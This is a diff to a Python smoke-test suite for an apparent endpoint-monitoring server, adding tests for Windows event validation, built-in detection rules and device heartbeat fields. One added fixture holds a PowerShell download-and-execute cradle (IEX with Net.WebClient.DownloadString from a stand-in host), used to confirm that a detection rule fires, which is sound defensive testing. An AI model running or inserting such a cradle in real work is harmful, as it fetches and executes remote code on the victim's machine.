@@ -272,15 +272,19 @@ def verify_windows_operations(call, device_id, key, item):
                   result="observed", context=dict(cmdlet_projection, reason="private host command line"))
     other_cmdlet = dict(cmdlet, id=str(uuid.uuid4()), context=dict(cmdlet_projection, commandName="Write-Output"))
     false_cmdlet_success = dict(cmdlet, id=str(uuid.uuid4()), result="success")
+    script = dict(powershell, id=str(uuid.uuid4()), action="script-block-processed", result="observed",
+                  context={"eventId": "4104", "recordId": "39", "scriptBlockId": block,
+                           "scriptText": "IEX (New-Object Net.WebClient).DownloadString('https://example.invalid/a.ps1')"})
     response = call("POST", "/device/events", key=key,
                     data={"events": [powershell, membership, reset_failed, invalid_runspace, false_success, invalid_sid,
                                      invalid_target, unconfirmed_result, unsupported_failure, wrong_source, wrong_category,
                                      logon, network_logon, false_logon, unlock, invalid_wts, policy_change, raw_policy,
-                                     cmdlet, other_cmdlet, false_cmdlet_success]})
-    expect(response == {"accepted": 7, "discarded": 14, "duplicates": 0}, "typed Windows outcome and identifier validation")
+                                     cmdlet, other_cmdlet, false_cmdlet_success, script]})
+    expect(response == {"accepted": 8, "discarded": 14, "duplicates": 0}, "typed Windows outcome and identifier validation")
     rows = call("GET", params("/events", deviceId=device_id, account=actor), actor="analyst")
     expect({row["id"]: row["context"] for row in rows} == {
         powershell["id"]: {"eventId": "4106", "recordId": "17", "scriptBlockId": block, "runspaceId": runspace},
+        script["id"]: script["context"],
         cmdlet["id"]: cmdlet_projection,
         membership["id"]: {"eventId": "4733", "recordId": "23",
                            "groupSid": "S-1-5-21-1-2-3-1001", "memberSid": "S-1-5-21-1-2-3-1002"},
@@ -289,6 +293,9 @@ def verify_windows_operations(call, device_id, key, item):
         unlock["id"]: unlock["context"],
         policy_change["id"]: policy_change["context"],
     }, "analyst timeline returns only the native event allowlist")
+    script_incidents = call("GET", params("/incidents", eventId=script["id"]), actor="analyst")
+    expect(any(incident["ruleId"] == "10000000-0000-4000-8000-000000000004" for incident in script_incidents),
+           "suspicious PowerShell text triggers the built-in incident rule")
 
 
 def verify_forwarded_operations(call, item):
@@ -392,7 +399,7 @@ def verify_observations(call, device_id, key, item, now):
     second = dict(observation, id=str(uuid.uuid4()), occurredAt=now.isoformat())
     session = dict(first, id=str(uuid.uuid4()), category="session", action="session-observed",
                    context={"activityState": "idle", "durationMs": "6000"})
-    invalid = dict(first, id=str(uuid.uuid4()), context=dict(first["context"], durationMs="60001"))
+    invalid = dict(first, id=str(uuid.uuid4()), context=dict(first["context"], durationMs="1200001"))
     forged = dict(first, id=str(uuid.uuid4()), source="different-source")
     malformed = dict(session, id=str(uuid.uuid4()), session="0x1f")
     legacy = dict(first, id=str(uuid.uuid4()), action="foreground-left",
@@ -947,6 +954,12 @@ def smoke(config):
         verify_origin_check(call)
         verify_screenshot_settings(call)
         verify_operations_validation(call)
+        builtin_rules = call("GET", "/rules", actor="owner")
+        expect(sum(1 for rule in builtin_rules if rule.get("builtin")) >= 6 and
+               any(rule["id"] == "10000000-0000-4000-8000-000000000004" for rule in builtin_rules),
+               "built-in detection rules are listed")
+        call("POST", "/rules", actor="owner", status=400,
+             data=dict(label="Wrong script rule", category="application", field="scriptText", mode="contains", pattern="secret"))
         old_policy = call("GET", "/policies", actor="owner")[0]
         call("POST", "/policies", actor="owner", status=400,
              data=dict(enabled=True, categories=["application"], applications=["synthetic.exe"],
@@ -991,9 +1004,26 @@ def smoke(config):
         expect(current_policy["version"] == policy["version"], "policy delivered")
         call("POST", "/device/heartbeat", key=key, status=204,
              data=dict(version="0.1.0", policyVersion=policy["version"], queueDepth=1,
-                       error="", sourceStatus={"session": "healthy"}))
+                       error="", sourceStatus={"session": "healthy"},
+                       hostDomain="corp.example.test", ipAddresses=["10.0.0.5", "192.168.1.5"],
+                       activeAccount="CORP\\user"))
         counts = call("GET", "/fleet/versions", actor="admin")
         expect(counts[0]["online"] == 1 and counts[0]["pending"] == 0, "heartbeat confirmed version")
+        fleet_item = call("GET", "/fleet/devices?q=trial-client", actor="admin")["items"][0]
+        details_item = call("GET", "/fleet/devices/" + device["deviceId"], actor="admin")
+        expect(fleet_item["hostDomain"] == "corp.example.test" and fleet_item["ipAddresses"] == ["10.0.0.5", "192.168.1.5"] and
+               fleet_item["activeAccount"] == "CORP\\user" and details_item["hostDomain"] == "corp.example.test" and
+               details_item["ipAddresses"] == ["10.0.0.5", "192.168.1.5"] and details_item["activeAccount"] == "CORP\\user",
+               "heartbeat identity fields appear in fleet and device details")
+        call("POST", "/device/heartbeat", key=key, status=400,
+             data=dict(version="0.1.0", policyVersion=policy["version"], queueDepth=1,
+                       error="", sourceStatus={}, ipAddresses=["not-an-ip"]))
+        call("POST", "/device/heartbeat", key=key, status=204,
+             data=dict(version="0.1.0", policyVersion=policy["version"], queueDepth=1,
+                       error="", sourceStatus={}, hostDomain="", ipAddresses=[], activeAccount=""))
+        preserved = call("GET", "/fleet/devices/" + device["deviceId"], actor="admin")
+        expect(preserved["hostDomain"] == "corp.example.test" and preserved["ipAddresses"] == ["10.0.0.5", "192.168.1.5"] and
+               preserved["activeAccount"] == "CORP\\user", "empty heartbeat identity fields do not erase known device network data")
         audit = call("GET", "/audit?action=rotate_windows_deployment_key&q=" + device["deviceId"] + "&limit=1", actor="owner")
         expect(len(audit) == 1 and audit[0]["target"] == device["deviceId"], "audit filters")
         previous = call("GET", f"/audit?action=rotate_windows_deployment_key&before={audit[0]['id']}&limit=1", actor="owner")
